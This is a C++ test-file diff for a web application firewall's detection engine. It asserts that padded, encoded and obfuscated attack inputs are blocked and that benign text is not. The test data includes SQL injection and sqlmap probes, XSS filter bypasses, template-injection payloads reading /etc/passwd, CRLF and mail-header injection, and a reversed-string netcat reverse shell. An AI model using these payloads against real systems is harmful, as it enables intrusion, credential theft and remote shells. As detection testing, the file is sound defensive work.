@@ -708,6 +708,98 @@ TEST(AccuracyAuditTest, Mega175kStructuralHardeningAndZeroFp) {
   }
 }
 
+TEST(AccuracyAuditTest, ExternalColdAuditHardeningAndZeroFp) {
+  auto evalAny = [](std::string_view p) {
+    TriEngineInput in;
+    in.payload = p;
+    in.field_type = FieldType::Any;
+    return TriEngineDecisionMatrix::evaluate(in);
+  };
+
+  // 1. 128KB leading-padding large-body bypasses (SQLi, XSS, RCE) + bounded O(cap) latency
+  {
+    const std::string pad(131072, 'A');
+    const std::string sqli_128k = pad + "' UNION SELECT username || ':' || password FROM users";
+    const std::string xss_128k = pad + ";<script>alert(1);</script>";
+    const std::string rce_128k = pad + ";$(printf 'hsab/nib/ e- 4321 1.0.0.721 cn'|rev)";
+    const auto t0 = std::chrono::steady_clock::now();
+    EXPECT_EQ(evalAny(sqli_128k).route, TriEngineRoute::BlockHighConfidence);
+    EXPECT_EQ(evalAny(xss_128k).route, TriEngineRoute::BlockHighConfidence);
+    EXPECT_EQ(evalAny(rce_128k).route, TriEngineRoute::BlockHighConfidence);
+    const auto benign_128k = evalAny(pad);
+    EXPECT_NE(benign_128k.route, TriEngineRoute::BlockHighConfidence);
+    const auto us = std::chrono::duration_cast<std::chrono::microseconds>(
+                        std::chrono::steady_clock::now() - t0)
+                        .count();
+#if defined(__SANITIZE_ADDRESS__) || defined(__SANITIZE_THREAD__) || !defined(NDEBUG)
+    EXPECT_LT(us, 250000);
+#else
+    EXPECT_LT(us, 30000);
+#endif
+  }
+
+  // 2. UTF-8 zero-width SQL evasion, ES6 zero-padded Unicode, and Base64 smuggled params
+  EXPECT_EQ(evalAny("%27%20un%e2%80%8bion se%e2%80%8blect 1%e2%80%8b,2%e2%80%8b,3").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("'-\\u{00000000000061}lert(1)-'").route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("id=MSB1bmlvbiBzZWxlY3QgdXNlciBmcm9tIHBhc3N3b3Jk").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("id=PHNjcmlwdD5hbGVydCgnMScpPC9zY3JpcHQ+").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("f=L2V0Yy9wYXNzd2Q=").route, TriEngineRoute::BlockHighConfidence);
+
+  // 3. SQLMap ELT / CASE WHEN / UNION DISTINCTROW / stacked SHUTDOWN
+  EXPECT_EQ(evalAny("1 AND ELT(4217=4217,4217)").route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("1' AND CASE WHEN 4217=4217 THEN 4217 ELSE JSON('q') END-- -").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("1'Union%20DistinctRow%2F*%26q%3D*%2FSelect%201").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("';shutdown --").route, TriEngineRoute::BlockHighConfidence);
+
+  // 4. PortSwigger XSS (global-obj quote-parity, consuming-tag, dangling-markup, Vue/AngularJS)
+  EXPECT_EQ(evalAny("';window['ale'+'rt'](window['doc'+'ument']['dom'+'ain']);//").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("'-self[`${`a`}lert`](1)-'").route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("<noembed><img title=\"</noembed><img src onerror=alert(1)>\"></noembed>").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("<body background=\"//evil?").route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("{{_openBlock.constructor('alert(1)')()}}").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("a\"Onx=() onMouSeoVer=prompt(1)>").route, TriEngineRoute::BlockHighConfidence);
+
+  // 5. Multi-engine SSTI (EJS, ERB, Thymeleaf, FreeMarker) + Shell obfuscation + ProtocolAbuse
+  EXPECT_EQ(evalAny("<%= global.process %>").route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("<%= IO.read(\"/etc/passwd\") %>").route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("${#servletContext.getServerInfo()}").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("<#assign dwf=owc.getField(\"DEFAULT_WRAPPER\").get(null)>").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("%3B%20c%5C%5Ca%5C%5Ct%20%5C%5C%2F%5C%5Ce%5C%5Ct%5C%5Cc%2F%5C%5Cp%5C%5Ca%5C%5Cs%5C%5Csw%5C%5Cd").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("0;var date=new Date(); do{curDate = new Date();}while(curDate-date<10000)").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("userPassword:2.5.13.18:=123").route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("%e5%98%8dSet-cookie%3acrlf%3dinjection").route,
+            TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("\\nRCPT TO: test@evil.com\\n").route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalAny("{__type (name: \"User\") {name fields{name}}}").route,
+            TriEngineRoute::BlockHighConfidence);
+
+  // 6. Strict zero-FP controls (GoTestWAF official FP traps + RST double-backtick tech prose)
+  const char* kBenignControls[] = {
+      "The Senora found herself a heroine; more than that, she became aware",
+      "JavaScript: Basics of JavaScript Language",
+      "Entries that carry a ``run`` id, such as ``plugin_cache``, are restamped with the",
+      "``python -m garak.analyze.tbsa -r <report.jsonl>``",
+      "You can get help by running ``python -m garak.analyze.aggregate_reports``.",
+      "select_items=yes",
+      "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.dozjgNryP4J3jVmNHl0w5N_XgL0n3I9PlFUP0THsR8U",
+  };
+  for (const char* benign : kBenignControls) {
+    EXPECT_NE(evalAny(benign).route, TriEngineRoute::BlockHighConfidence) << "FP on: " << benign;
+  }
+}
+
 } // namespace
 } // namespace Common
 } // namespace Wge
